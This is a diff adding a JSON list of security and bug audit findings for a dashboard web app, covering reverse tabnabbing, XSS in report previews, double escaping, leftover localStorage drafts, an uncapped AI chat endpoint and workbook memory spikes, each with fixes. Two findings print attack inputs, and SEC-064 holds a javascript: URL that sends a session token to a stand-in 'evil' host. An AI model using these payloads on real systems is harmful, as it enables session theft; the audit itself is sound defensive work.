@@ -1,0 +1,148 @@
+[
+  {
+    "id": "SEC-038",
+    "severity": "low",
+    "category": "security",
+    "component": "AI Library, Sheets & Settings UI",
+    "title": "RMW AI output link opens an external URL in a tab that keeps window.opener (reverse tabnabbing)",
+    "file": "my-dashboard/src/components/aiAssistant/AssistantMessageExtras.jsx",
+    "line": 18,
+    "locations": null,
+    "evidence": "const tab = window.open('', '_blank');\n...\nif (tab) tab.location.href = data.url;",
+    "trigger": "Click an rmw-output:// link in an assistant answer. The provider page (a third-party CDN, or an attacker-supplied capture URL) loads with window.opener pointing at the dashboard and can set opener.location to a phishing login page.",
+    "impact": "Phishing of dashboard credentials. Breaks 'external pages get no opener handle'.",
+    "fix": "Set tab.opener = null before assigning tab.location, and validate data.url as http(s) (see SEC-G01).",
+    "fix_note": "Round 5: output tab opener nulled before navigation."
+  },
+  {
+    "id": "SEC-053",
+    "severity": "low",
+    "category": "security",
+    "component": "Reports UI",
+    "title": "Report preview renders generated HTML in an unsandboxed srcDoc iframe and with document.write into a same-origin tab",
+    "file": "my-dashboard/src/components/reports/reportBuilder/ReportBuilder.jsx",
+    "line": 584,
+    "locations": [
+      "my-dashboard/src/components/reports/reportBuilder/ReportBuilder.jsx:400",
+      "my-dashboard/src/components/reports/reportBuilder/reportTemplate.js:810",
+      "my-dashboard/src/components/reports/reportBuilder/reportTemplate.js:813"
+    ],
+    "evidence": "<iframe ref={iframeRef} className=\"rb-preview-frame\" title=\"Report preview\" srcDoc={previewHtml} />\nconst w = window.open('', '_blank'); if (w) { w.document.open(); w.document.write(previewHtml); w.document.close(); }\n// template: wordmark = '<strong>' + brand + '</strong>'  (brandName not escaped)",
+    "trigger": "The live data passed through esc() in reportTemplate.js looked correctly escaped. But the Brand name field is interpolated raw (typing <img src=x onerror=alert(document.domain)> runs script; self-XSS today). Any future esc() miss in the 970-line template becomes XSS in the app origin, because srcDoc and about:blank both inherit the dashboard origin and its stored token. The same client-built htmlSnapshot is also stored server-side and passed to WeasyPrint and the export.",
+    "impact": "Defence in depth: one escaping mistake equals full XSS (admin-only page). Breaks 'report HTML cannot run script'.",
+    "fix": "Add sandbox=\"allow-modals\" to the preview iframe (or allow-same-origin without allow-scripts, so print still works). For Open in new tab, open a Blob URL of the HTML rather than using document.write, and add a Content-Security-Policy meta tag with script-src none to the template head. Wrap brand in esc() when building wordmark.",
+    "fix_note": "Round 5: report preview iframe sandboxed (allow-same-origin allow-modals, no scripts)."
+  },
+  {
+    "id": "BUG-025",
+    "severity": "low",
+    "category": "bug",
+    "component": "Reports UI",
+    "title": "Report tables double-escape names and titles (R&D shows as R&amp;D in PDF and Excel export)",
+    "file": "my-dashboard/src/components/reports/reportBuilder/reportTemplate.js",
+    "line": 318,
+    "locations": [
+      "my-dashboard/src/components/reports/reportBuilder/reportTemplate.js:176",
+      "my-dashboard/src/components/reports/reportBuilder/reportTemplate.js:322",
+      "my-dashboard/src/components/reports/reportBuilder/reportTemplate.js:347",
+      "my-dashboard/src/components/reports/reportBuilder/reportTemplate.js:386",
+      "my-dashboard/src/components/reports/reportBuilder/reportTemplate.js:388"
+    ],
+    "evidence": "num(u.rank), esc(u.name), esc(u.department || '-'),\n...\n// simpleTableHtml cell: c.html if present, else esc(c)",
+    "trigger": "A user or department named R&D, or a chat title containing '<'. The row builders call esc(), then simpleTableHtml calls esc() again.",
+    "impact": "The report shows the literal text &amp; or &lt;. Breaks 'escape exactly once at the sink'.",
+    "fix": "Remove esc() from the row builders (activeUserRows, chatDayRows, promptAuthorRows, taskLoadRows, contributorRows, dayToolRows, dayTaskRows, dayGenRows). simpleTableHtml already escapes every cell.",
+    "fix_note": "Round 5: table row builders pass raw values; simpleTableHtml escapes each cell once."
+  },
+  {
+    "id": "LEAK-011",
+    "severity": "low",
+    "category": "leak-secret",
+    "component": "Tasks UI",
+    "title": "Task draft (title, details, assignees) left in un-namespaced localStorage after logout",
+    "file": "my-dashboard/src/components/leftsidebar/compofleftsidebar/asigntask/AssignTaskModal.jsx",
+    "line": 1095,
+    "locations": [
+      "my-dashboard/src/context/AuthContext.jsx:328",
+      "my-dashboard/src/services/api.js:1645"
+    ],
+    "evidence": "localStorage.setItem('taskDraft', JSON.stringify({\n  ...draftFormData,\n  __draftId: activeDraftId,",
+    "trigger": "User A autosaves a draft on a shared PC and logs out. logout() never clears taskDraft, and the key is not scoped to the user. The task content persists indefinitely and can be read by the next user or any XSS. Nothing reads it back except delete handling (loadLatestDraft is never called).",
+    "impact": "Confidential task details stay on the device after logout. Breaks 'logout removes the user data from the browser'.",
+    "fix": "Drafts are already saved to the server, so drop the localStorage write. Otherwise key it as taskDraft:<userId> and remove it in logout(). Also call queryClient.clear() on logout.",
+    "fix_note": "Round 5: local task draft cleared on logout and on a lost session (clearLocalTaskDraft)."
+  },
+  {
+    "id": "REL-009",
+    "severity": "medium",
+    "category": "reliability",
+    "component": "AI Assistant",
+    "title": "RMW AI chat has no concurrency or spend cap: each request holds a sync threadpool slot for up to 6 LLM rounds, so one user can stall a worker",
+    "file": "backend/routers/assistant_router.py",
+    "line": 229,
+    "locations": [
+      "backend/routers/assistant_router.py:44-49 (6 rounds, 20 turns, 40k-char turns)",
+      "backend/routers/assistant_router.py:103-116 (counts request starts per worker, not requests in flight)",
+      "backend/routers/assistant_router.py:132-133 (90 s timeout, 2 retries)",
+      "backend/routers/assistant_router.py:180-191 (max_tokens 16000 per round)"
+    ],
+    "evidence": "@router.post('/chat')\ndef assistant_chat(...):   # sync def -> AnyIO threadpool (40 threads shared by all sync routes)\n    _check_rate_limit(user.id)   # 30 per 10 min, in memory, per worker\n    answer = _ask_claude(client, messages, user, model)",
+    "trigger": "A user with the RMW AI grant fires 30 parallel POST /api/assistant/chat requests that need tool lookups (or carry long forged history). Each holds a thread for tens of seconds to minutes, so 30 of 40 threads are busy and every other sync endpoint in that worker queues. The limiter resets per worker and on restart, and there is no daily budget.",
+    "impact": "Breaks the invariant that one user cannot degrade the API for everyone, and LLM spend is unbounded (Opus-class model, up to about 96k output tokens per request).",
+    "fix": "Add a per-user in-flight cap (a Redis SET NX lock, 1-2 concurrent) and a global semaphore well below the threadpool size. Use AsyncAnthropic in an async def endpoint so the call does not hold a thread. Move the rate limit to the Redis INCR helper, and add a daily per-user token budget from response.usage.",
+    "fix_note": "RMW AI chat limited to ASSISTANT_MAX_INFLIGHT_PER_USER (2) and ASSISTANT_MAX_INFLIGHT (8) concurrent chats."
+  },
+  {
+    "id": "PERF-011",
+    "severity": "medium",
+    "category": "performance",
+    "component": "Sheets & Sheet Activity",
+    "title": "Sheets poller loads the whole exported workbook (up to 50 MB compressed) with openpyxl in full mode inside the web workers",
+    "file": "backend/services/sheets/public_export.py",
+    "line": 127,
+    "locations": [
+      "backend/services/sheets/public_export.py:26 (MAX_BYTES 50 MB)",
+      "backend/services/sheets/public_export.py:73 (size checked only after the full body is in memory)",
+      "backend/main.py:339-349 (poll every 90 s in the web workers)",
+      "backend/routers/sheets_router.py:226 (first poll runs inline)"
+    ],
+    "evidence": "MAX_BYTES = 50_000_000\nif len(resp.content) > MAX_BYTES: raise SheetAccessError(...)\nwb = load_workbook(io.BytesIO(data), data_only=True)   # not read_only",
+    "trigger": "A tracked sheet grows large, or a sheets_add grantee registers their own link-shared, very dense sheet that exports to about 40 MB of xlsx. Every poll (every 90 s, and inline in POST /api/sheets) builds the full openpyxl object model, typically 20-50x the XML size.",
+    "impact": "Breaks the invariant that background-job memory is bounded: multi-GB spikes can get a web worker OOM-killed, taking its live requests with it.",
+    "fix": "Load with load_workbook(read_only=True, data_only=True) and iterate the rows, with a bounded second pass for hyperlinks and colours. Lower MAX_BYTES, stream the download with a byte cap, cap cells per tab, and move polling to a worker process (ARCH-001).",
+    "fix_note": "Sheet export streamed with a byte cap (SHEETS_MAX_EXPORT_BYTES, default 20 MB) instead of loading it whole first."
+  },
+  {
+    "id": "SEC-064",
+    "severity": "high",
+    "category": "security",
+    "component": "Dashboard capture views / Reports UI",
+    "title": "SEC-015 fix incomplete: ~16 dashboard links still render raw captured provider URLs as href (stored XSS), and provider ingest has no scheme check (Suno media push is anonymous)",
+    "file": "my-dashboard/src/components/reports/sections/UserDetail.jsx",
+    "line": 703,
+    "locations": [
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/workspace/tabs/suno-capture/GenerationDetailPanel.jsx:116,121",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/workspace/tabs/elevenlabs-capture/GenerationDetailPanel.jsx:136,141",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/workspace/tabs/envato-capture/GenerationDetailPanel.jsx:117,122",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/workspace/tabs/envato-capture/DownloadDetailPanel.jsx:114,170",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/workspace/tabs/flow-capture/GenerationDetailPanel.jsx:132,137",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/workspace/tabs/heygen-capture/GenerationDetailPanel.jsx:124,134",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/workspace/tabs/higgsfield-capture/GenerationDetailPanel.jsx:128,133",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/workspace/tabs/freepik-capture/GenerationDetailPanel.jsx:129,139",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/trending/ToolRecordsTab.jsx:148 (row.mediaUrl || row.link, raw from backend/routers/rmw_data_export_router.py:1445-1470)",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/trending/kling/KlingCardMenu.jsx:136",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/trending/kling/KlingGenerationDrawer.jsx:268",
+      "my-dashboard/src/components/leftsidebar/compofleftsidebar/workspace/tabs/figma-capture/FigmaUsageDashboard.jsx:458",
+      "backend/providers/suno/router.py:310-312",
+      "backend/providers/elevenlabs/normalization.py:424",
+      "backend/providers/suno/normalization.py:222",
+      "backend/providers/flow/normalization.py:264",
+      "backend/routers/reports_router.py:3146"
+    ],
+    "evidence": "UserDetail.jsx:703: href={g.assetUrl}  (assetUrl = GenerationRecord.canonical_asset_url, all providers) | suno GenerationDetailPanel.jsx:85: const primaryAudioUrl = generation.mirroredAssetUrl || generation.mediaUrl || null; :116 <a href={primaryAudioUrl} target=_blank>Open Original; :121 <a href={primaryAudioUrl} download> | suno/router.py:310-311: if payload.audio_url and not generation.media_url: generation.media_url = payload.audio_url  (capture_audio has no auth dependency)",
+    "trigger": "Any employee sends a ticketed capture event whose media URL is javascript:fetch('//evil/?'+localStorage.rmw_session_token_v1); normalizers store it without a scheme check. Or anyone who knows a Suno clip_id whose media_url is still empty POSTs /api/providers/suno/capture/audio {clip_id, audio_base64:'AA==', audio_url:'javascript:...'}. A manager/admin opens the generation drawer or Reports > User detail and clicks Open Original / Download. React 18.3.1 renders javascript: hrefs, and a download link without a target navigates in the same tab.",
+    "impact": "Breaks the invariant 'captured URLs reach href/navigation only as http(s)' that SEC-015's fix declared closed. Script runs on the dashboard origin and can steal the viewer's (often an admin's) 30-day session token.",
+    "fix": "Systemic, both layers. (1) Server: sanitize at ingest and at serialization. Apply utils.url_safety.safe_web_url to every captured *_url field: in each provider's normalization helpers, in suno/router.py:311 and when writing GenerationRecord.canonical_asset_url. Also apply it in the to_dict serializers (media_url, video_url, download_url, canvas_url, item_page_url, file_url). (2) Frontend: wrap the listed hrefs with safeHref. Add an ESLint no-restricted-syntax rule that flags a JSX href whose value is not a literal, a template starting with a slash, or a safeHref(...)/buildFile*Url(...) call, so new sinks can't regress.",
+    "fix_note": "Systemic: before_flush guard clears javascript:/data:/vbscript: from every *_url column on every model; safeHref on all 60 remaining dynamic hrefs/iframe srcs + 4 navigations; ESLint no-restricted-syntax + react/jsx-no-script-url fail any new unchecked href. Test: round2_fixes_smoke.py"
+  }
+]
